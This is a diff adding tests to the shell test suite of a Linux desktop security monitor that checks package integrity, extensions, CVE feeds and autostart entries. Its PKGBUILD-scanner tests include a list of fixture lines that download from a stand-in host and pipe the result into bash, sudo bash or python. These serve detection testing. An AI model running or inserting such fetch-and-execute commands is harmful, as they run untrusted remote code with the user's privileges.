@@ -456,6 +456,10 @@ model_test=$(node -e "
     files:[{kind:'changed',package:'coreutils',path:'/usr/bin/ls',why:'Size mismatch'},{kind:'perms',package:'x',path:'/usr/bin/x',why:'GID mismatch'}]});
   const intClean = mod.integrityChecks({ok:true, available:true, ageDays:0, stale:false, perms:2, other:0, missing:0, files:[]});
   const intStale = mod.integrityChecks({ok:true, available:true, ageDays:20, stale:true, perms:0, other:0, missing:0, files:[]});
+  const newRows = { intFailed: mod.integrityChecks({ok:false, error:'pacman could not finish the check'}),
+    extUnfinished: mod.extChecks({ok:true, listOk:true, listSize:280, failed:1, incomplete:['big.pub'], editors:[{editor:'VS Code',count:3}], browsers:[], findings:[]}),
+    osvNote: mod.osvLimitNote ? mod.osvLimitNote({ok:true, scanned:150, overLimit:7}) + '|' + mod.osvLimitNote({ok:true, scanned:3, overLimit:0}) : '',
+    osvState: mod.sourceState({ok:true, failed:0, overLimit:7}) };
   const exRow = mod.archRow({name:'AVG-X1',severity:'High',packages:'p',fixed:'1',cves:['CVE-2026-7777'],date:'2026-01-01'});
   mod.weaponMerge([exRow], null, null, {ok:true, cves:{'CVE-2026-7777':['EUVD']}});
   const exEvidence = mod.exploitEvidence(exRow);
@@ -588,6 +592,7 @@ model_test=$(node -e "
     riskOverlap: riskOverlap, weaponNoCrash: weaponNoCrash, eolRowsT: eolRowsT, eolEmpty: eolEmpty,
     extRowsT: extRowsT, extClean: extClean, extNoList: extNoList,
     pkgRows: pkgRows, pkgClean: pkgClean,
+    newRows: newRows,
     intNone: intNone, intChanged: intChanged, intClean: intClean, intStale: intStale,
     exNoFw: exNoFw, exFw: exFw, exNone: exNone, binRows: binRows,
     eolGrouped: eolGrouped, progNoteGone: progNoteGone, progNote: progNote, progNoteEmpty: progNoteEmpty,
@@ -655,6 +660,12 @@ if [[ -n $model_test ]]; then
     jq -e '.intClean[0].status == "ok" and (.intClean[0].detail | test("today")) and (.intClean[0].detail | test("2 with different permissions"))' <<<"$model_test"
   t "SentryModel.integrityChecks: a stale result warns the timer isn't running" \
     jq -e '.intStale | length == 1 and .[0].status == "warn" and (.[0].detail | test("timer"))' <<<"$model_test"
+  t "SentryModel.integrityChecks: a check that failed says so, never ok" \
+    jq -e '.newRows.intFailed | length == 1 and .[0].status == "unknown" and (.[0].detail | test("^Not checked: pacman"))' <<<"$model_test"
+  t "SentryModel.extChecks: an unfinished scan is named and not called clean" \
+    jq -e '.newRows.extUnfinished[0] | .status == "unknown" and (.detail | test("Not fully scanned for hidden code: big.pub")) and (.detail | test("no hidden code") | not)' <<<"$model_test"
+  t "SentryModel: packages past the OSV limit show as partial, with a note" \
+    jq -e '.newRows.osvState == "partial" and .newRows.osvNote == "7 packages were not checked: only the first 150 are looked up.|"' <<<"$model_test"
   t "SentryModel: an EUVD-exploited CVE is tagged EXPLOITED, naming EUVD" \
     jq -e '.exEvidence.label == "EXPLOITED" and (.exEvidence.reason | test("EUVD")) and .exRisk.tier == "HIGH" and (.exRisk.reasons[0] | test("EUVD"))' <<<"$model_test"
   t "SentryModel.exposeChecks: an unsandboxed service open to all with no firewall warns" \
@@ -941,6 +952,9 @@ cve_bad_json=$(jq -c . <<<"$cve_bad")
 t "cve-fetch returns an error object for an unknown id" \
   jq -e '.ok == false and (.error | length > 0)' <<<"$cve_bad_json"
 
+cve_none=$(./cve-fetch 2>/dev/null)
+t "cve-fetch without an id is an error object, not a crash" jq -e '.ok == false and (.error | test("expects a CVE id"))' <<<"$cve_none"
+
 echo
 echo "== epss-fetch live =="
 
@@ -1206,6 +1220,11 @@ printf 'Name: barepy\nVersion: 1.0\n' >"$env7/mise/python/3.0.0/lib/python3.0/si
 t "osv-fetch: by default only confirmed public packages are sent (cargo crates.io, npm with a public-registry record, mise included)" \
   bash -c "[[ \$(jq -r '.package.name' '$env7/net/sent.log' | sort | tr '\n' ' ') == 'pub pubtool ripgrep ' ]]"
 
+lim=$(osv_pkgs SENTRY_OSV_UNCONFIRMED=1)
+t "osv-fetch: packages past the limit are counted, not dropped silently" jq -e '.scanned == 0 and .overLimit == 4' <<<"$lim"
+t "osv-fetch: under the limit nothing is reported as left out" \
+  jq -e '.scanned == 0 and .overLimit == 0' <<<"$(osv_pkgs SENTRY_TEST_CARGO=/nonexistent SENTRY_TEST_NPM=/nonexistent SENTRY_TEST_PIP=/nonexistent)"
+
 # mise-managed installs are read from disk; alias symlinks are not re-read.
 env5b=$(new_env)
 mkdir -p "$env5b/cache" "$env5b/mise/node/1.0.0/lib/node_modules/lodash" \
@@ -1365,6 +1384,15 @@ t "ext-fetch: an unsigned Firefox add-on in the profile is flagged, system ones 
 t "ext-fetch: counts and what was checked" jq -e '.ok == true and .count == 4 and .bad == 2 and .listSize == 2 and .editors == [{"editor":"VS Code","count":3}]' <<<"$xj"
 xj2=$(XDG_RUNTIME_DIR="$envx/rt" SENTRY_TEST_HOME="$X" SENTRY_TEST_EXT_FILE="$envx/list.json" ./ext-fetch 2>/dev/null)
 t "ext-fetch: a second run reuses the per-folder scan and finds the same" jq -e '.count == 4 and .bad == 2' <<<"$xj2"
+# A scan that runs out of time is not a clean result, and is tried again.
+envx4=$(new_env); chmod 700 "$envx4"
+mkdir "$envx4/late"; cp ext-fetch "$envx4/late/"; printf '#!/bin/bash\nexit 124\n' >"$envx4/late/timeout"; chmod +x "$envx4/late/timeout"
+sed "s|^readonly SENTRY_BIN_TIMEOUT=.*|readonly SENTRY_BIN_TIMEOUT=$envx4/late/timeout|" _sentry-lib.sh >"$envx4/late/_sentry-lib.sh"
+xslow() { XDG_RUNTIME_DIR="$envx4" SENTRY_TEST_HOME="$X" SENTRY_TEST_EXT_FILE="$envx/list.json" "$1/ext-fetch" 2>/dev/null; }
+xj5=$(xslow "$envx4/late")
+t "ext-fetch: an extension whose scan ran out of time is reported as incomplete" jq -e '.failed == 3 and (.incomplete | index("hide.pub")) != null' <<<"$xj5"
+xj5=$(xslow .)
+t "ext-fetch: an unfinished scan is not saved as clean" jq -e '.failed == 0 and .incomplete == [] and ([.findings[] | select(.kind == "hidden-code") | .id] == ["hide.pub"])' <<<"$xj5"
 envx2=$(new_env); chmod 700 "$envx2"
 xj3=$(XDG_RUNTIME_DIR="$envx2" SENTRY_TEST_HOME="$X" SENTRY_TEST_EXT_URL="https://127.0.0.1:9/x" ./ext-fetch 2>/dev/null)
 t "ext-fetch: with no list it still scans for hidden code and says the list is missing" jq -e '.ok == true and .listOk == false and .failed == 1 and ([.findings[] | select(.kind == "hidden-code")] | length == 1)' <<<"$xj3"
@@ -1418,6 +1446,42 @@ t "pkgbuild-fetch: a download in the root install script is a warning" jq -e 'le
 t "pkgbuild-fetch: a build-time download is only a note, found via the package base" jq -e 'length == 1 and .[0].package == "sub-pkg" and .[0].status == "info"' <<<"$(kk build-download)"
 t "pkgbuild-fetch: a clean package gives nothing" jq -e '[.findings[] | select(.package == "fine")] | length == 0' <<<"$kj"
 t "pkgbuild-fetch: counts packages, cached scripts and warnings" jq -e '.ok == true and .packages == 4 and .withBuildScript == 3 and .count == 6' <<<"$kj"
+# One build script per line: which kind and status it gives ("-" for none).
+pkgline() { # file line
+  printf 'build() {\n%b\n}\n' "$2" >"$1"
+  SENTRY_TEST_PACMAN="$envk2/bin/pacman" SENTRY_TEST_PACMAN_DB="$envk2/db" SENTRY_TEST_HOME="$envk2/home" ./pkgbuild-fetch 2>/dev/null |
+    jq -r '[.findings[] | "\(.kind):\(.status):\(.line)"] | join(",") | if . == "" then "-" else . end'
+}
+pb="$envk2/home/.cache/yay/sneaky/PKGBUILD"
+while IFS= read -r l; do
+  t "pkgbuild-fetch: flagged as run: $l" test "$(pkgline "$pb" "$l")" = pipe-to-shell:warn:2
+done <<'EOF'
+curl -s https://x.example/a | /bin/bash
+curl -s https://x.example/a | env bash
+curl -s https://x.example/a | /usr/bin/env A=1 bash -s
+curl -s https://x.example/a | sudo -E bash
+curl -s https://x.example/a | sudo -u root bash
+curl -s https://x.example/a | python3
+curl -s https://x.example/a | python3 -
+curl -s https://x.example/a | tac | sh
+curl -s https://x.example/a |\\\n  bash
+curl -s https://x.example/a |\n  bash
+EOF
+while IFS= read -r l; do
+  t "pkgbuild-fetch: only a note: $l" test "$(pkgline "$pb" "$l")" = build-download:info:2
+done <<'EOF'
+curl -s https://x.example/a | python3 -m json.tool
+curl -sO https://x.example/a || sh fallback
+curl -s https://x.example/a | tar xz
+npm install some-package
+npm install -g some-package
+EOF
+for l in 'npm install' 'npm install --offline' 'npm ci' 'make install' 'yarn install --pure-lockfile --cache-folder "${srcdir}/c"' \
+  'npm install -g --prefix "$pkgdir/usr" "$srcdir/x.tgz"' 'pip install --no-deps .'; do
+  t "pkgbuild-fetch: a normal build step gives nothing: $l" test "$(pkgline "$pb" "$l")" = -
+done
+printf 'build() {\n  make\n}\n' >"$pb"
+t "pkgbuild-fetch: npm install in the root install script is a warning" test "$(pkgline "$envk2/db/sneaky-1-1/install" 'npm install some-package')" = install-download:warn:2
 kj2=$(./pkgbuild-fetch 2>/dev/null)
 t "pkgbuild-fetch runs on this machine" jq -e '.ok == true' <<<"$kj2"
 
@@ -1451,7 +1515,7 @@ t "integrity-check: a changed data file outside program folders is 'other'" jq -
 t "integrity-check: /var, Java default links, mtime-only and backup files are ignored" jq -e '[.files[].path] | (index("/var/lib/nordvpn/data/servers.dat") == null) and (index("/usr/lib/jvm/default") == null) and (index("/usr/bin/bar") == null) and (index("/etc/skel/.bashrc") == null)' <<<"$ij"
 t "integrity-check: permissions and missing files are counted" jq -e '.perms == 1 and .missing == 1 and .changed == 3 and .other == 1' <<<"$ij"
 envi2=$(new_env); mkdir -p "$envi2/bin"
-printf '#!/bin/bash\nprintf "warning: x: /usr/bin/odd\\001name (Size mismatch)\\n" >&2\nexit 1\n' >"$envi2/bin/pacman"; chmod +x "$envi2/bin/pacman"
+printf '#!/bin/bash\nprintf "warning: x: /usr/bin/odd\\001name (Size mismatch)\\n" >&2\necho "x: 3 total files, 1 altered file"\nexit 1\n' >"$envi2/bin/pacman"; chmod +x "$envi2/bin/pacman"
 SENTRY_TEST_PACMAN="$envi2/bin/pacman" ./integrity-check --out "$envi2/i.json"
 t "integrity-check: a control character in a path still gives valid JSON" jq -e '.files[0].path == "/usr/bin/odd?name"' "$envi2/i.json"
 t "integrity-check: the result is readable by everyone" bash -c "[[ \$(stat -c %a '$envi/out/integrity.json') == 644 ]]"
@@ -1462,6 +1526,16 @@ fj=$(SENTRY_TEST_INTEGRITY_FILE="$envi/out/integrity.json" ./integrity-fetch)
 t "integrity-fetch marks a result older than 10 days as stale" jq -e '.stale == true and .ageDays >= 15' <<<"$fj"
 fj=$(SENTRY_TEST_INTEGRITY_FILE="$envi/none.json" ./integrity-fetch)
 t "integrity-fetch says 'not set up' when there is no result" jq -e '.ok == true and .available == false' <<<"$fj"
+# pacman itself failing (exit 1, like "something differs", or stopped part-way)
+# means nothing was verified.
+for how in 'echo "error: failed to initialize alpm library" >&2; exit 1' 'echo "bash: 3 total files, 0 altered files"; exit 137'; do
+  printf '#!/bin/bash\n%s\n' "$how" >"$envi2/bin/pacman"
+  SENTRY_TEST_PACMAN="$envi2/bin/pacman" ./integrity-check --out "$envi2/f.json"; irc=$?
+  t "integrity-check: pacman failing is a failure, not a clean result (${how##*; })" jq -e --argjson rc "$irc" '.ok == false and $rc == 1' "$envi2/f.json"
+  t "integrity-fetch passes that failure on (${how##*; })" jq -e '.ok == false and (.error | test("no files were verified"))' <<<"$(SENTRY_TEST_INTEGRITY_FILE="$envi2/f.json" ./integrity-fetch)"
+done
+echo '{"ok":true,"source":"integrity","pacmanExit":255,"files":[],"changed":0,"total":0}' >"$envi2/f.json"
+t "integrity-fetch: an older root copy's false all-clear is refused" jq -e '.ok == false' <<<"$(SENTRY_TEST_INTEGRITY_FILE="$envi2/f.json" ./integrity-fetch)"
 fj=$(./integrity-fetch)
 t "integrity-fetch runs on this machine" jq -e '.ok == true' <<<"$fj"
 t "integrity-install refuses to run without root" bash -c "! ./integrity-install 2>/dev/null"
@@ -1535,6 +1609,9 @@ printf '%s' '{"ok":true,"advisories":[{"name":"AVG-1","packages":"foo=1.0-1","se
 XDG_RUNTIME_DIR="$envs/rt" SENTRY_TEST_PACMAN_DB="$envs/db" SENTRY_TEST_PACMAN="$envs/bin/pacman" SENTRY_TEST_ARCH_JSON="$envs/arch.json" ./sbom-export --out "$envs/v.cdx.json" >/dev/null 2>&1
 t "sbom-export: confirmed advisories are listed against their package" jq -e '[.vulnerabilities[] | select(.id == "AVG-1")][0] | (.affects[0].ref | startswith("pkg:alpm/arch/foo@")) and .analysis == null' "$envs/v.cdx.json"
 t "sbom-export: unconfirmed advisories are listed as in triage" jq -e '[.vulnerabilities[] | select(.id == "AVG-2")][0].analysis.state == "in_triage"' "$envs/v.cdx.json"
+echo '{"ok":true,"advisories":[{"name":"AVG-3","packages":"foo=1.0-1;bar=1:2.0-1","severity":"High","fixed":"","cves":[]}]}' >"$envs/two.json"
+XDG_RUNTIME_DIR="$envs/rt" SENTRY_TEST_PACMAN_DB="$envs/db" SENTRY_TEST_PACMAN="$envs/bin/pacman" SENTRY_TEST_ARCH_JSON="$envs/two.json" ./sbom-export --out "$envs/two.cdx.json" >/dev/null 2>&1
+t "sbom-export: an advisory lists every package it affects" jq -e '[.vulnerabilities[0].affects[].ref | capture("arch/(?<n>[a-z]+)@").n] == ["foo","bar"]' "$envs/two.cdx.json"
 jq -cn '{ok: true, advisories: [range(0; 2000) | {name: "AVG-\(.)", packages: "foo=1.0-1", severity: "High", type: ("x" * 60), fixed: "1.1-1", cves: ["CVE-2026-1"]}]}' >"$envs/many.json"
 XDG_RUNTIME_DIR="$envs/rt" SENTRY_TEST_PACMAN_DB="$envs/db" SENTRY_TEST_PACMAN="$envs/bin/pacman" SENTRY_TEST_ARCH_JSON="$envs/many.json" ./sbom-export --out "$envs/many.cdx.json" >/dev/null 2>&1
 t "sbom-export: more advisories than fit in one argument (128 KB) still export" jq -e '.vulnerabilities | length == 2000' "$envs/many.cdx.json"
@@ -1830,6 +1907,22 @@ pj=$(posture)
 t "posture-fetch: a new autostart entry is flagged" jq -e '.checks[] | select(.id=="persistence") | .status == "warn" and .entries == ["user ~/.config/autostart/b.desktop"]' <<<"$pj"
 pj=$(posture --accept)
 t "posture-fetch --accept clears the new-entry warning" jq -e '.checks[] | select(.id=="persistence") | .status == "ok"' <<<"$pj"
+# Hyprland's Lua config starts programs too; key bindings only run when pressed.
+mkdir -p "$H/.config/hypr"
+cat >"$H/.config/hypr/autostart.lua" <<'EOF'
+-- o.launch_on_start("commented")
+o.launch_on_start("one")
+hl.on("hyprland.start", function()
+  hl.exec_cmd("two")
+end)
+hl.dispatch(hl.dsp.exec_cmd("three"))
+o.bind("SUPER + X", "Four", hl.dsp.exec_cmd("four"))
+os.execute("five")
+EOF
+pj=$(posture)
+t "posture-fetch: new Hyprland Lua autostart lines are flagged, comments and key bindings are not" jq -e '.checks[] | select(.id=="persistence") | .status == "warn"
+  and ([.entries[] | capture("\"(?<n>[a-z]+)\"\\)+$").n] | sort) == ["five","one","three","two"]' <<<"$pj"
+rm "$H/.config/hypr/autostart.lua"
 # A clean machine: everything required, ufw on, sshd off.
 printf '[options]\nSigLevel = Required DatabaseOptional\n[core]\nInclude = /etc/pacman.d/mirrorlist\n' >"$P/etc/pacman.conf"
 echo 'ENABLED=yes' >"$P/etc/ufw/ufw.conf"
@@ -2081,6 +2174,7 @@ t "integrity-check: the test override is ignored as root" grep -qF '[[ $EUID != 
 at=$(new_env); cp -a "$ROOT/." "$at/plugin"; AX="$at/x"; mkdir -p "$AX"
 cat >"$at/curl" <<'EOF'
 #!/bin/bash
+[[ -n ${FAKE_LAST:-} && $* == *"startIndex=50"* ]] && FAKE=$FAKE_LAST
 o="" w=0; while (($#)); do case $1 in -o) o=$2; shift;; -w) w=1; shift;; esac; shift; done
 if [[ -n $o ]]; then cat "$FAKE" >"$o"; else cat "$FAKE"; fi; ((w)) && printf 200; exit 0
 EOF
@@ -2113,6 +2207,12 @@ t "1500 matching Arch entries are all reported" jq -e '.ok == true and (.unconfi
 sed 's/AVG-/BIG-/g' "$AX/big.json" | sed 's/"other"/"sudo"/g' >"$AX/over.json"
 t "an impossible number of matches is an error, not a hang" jq -e '.ok == false' <<<"$(attack "$AX/over.json" arch-fetch)"
 t "every panel check has a time limit" test "$(grep -cE 'command = \[(arch|kev|nvd|alerts|osv|ghsa|needrestart|trivy|aur|restart|firmware|epss|exploitdb|fix|cve)Path' Panel.qml)" = 0
+
+# NVD lists oldest first: past the limit, the newest page must be the one kept.
+nvdpage() { jq -nc --arg id "$1" --argjson n "$2" '{totalResults:$n,vulnerabilities:[{cve:{id:$id,published:"2026-01-01"}}]}'; }
+nvdpage CVE-2026-1 250 >"$AX/nvd1.json"; nvdpage CVE-2026-2 250 >"$AX/nvd2.json"; nvdpage CVE-2026-3 200 >"$AX/nvd3.json"
+t "nvd-fetch: with more results than the limit, the newest are kept" jq -e '[.cves[].id] == ["CVE-2026-2"]' <<<"$(FAKE_LAST="$AX/nvd2.json" attack "$AX/nvd1.json" nvd-fetch)"
+t "nvd-fetch: at the limit one page is enough" jq -e '[.cves[].id] == ["CVE-2026-3"]' <<<"$(FAKE_LAST="$AX/nvd2.json" attack "$AX/nvd3.json" nvd-fetch)"
 
 fixans() { echo "{\"containers\":{\"cna\":{\"affected\":$1}}}" >"$AX/fix.json"; attack "$AX/fix.json" fix-fetch CVE-2026-1001:sudo | jq -r '.fixed | length'; }
 lt='{"status":"affected","version":"0","lessThan":"0.9"}'
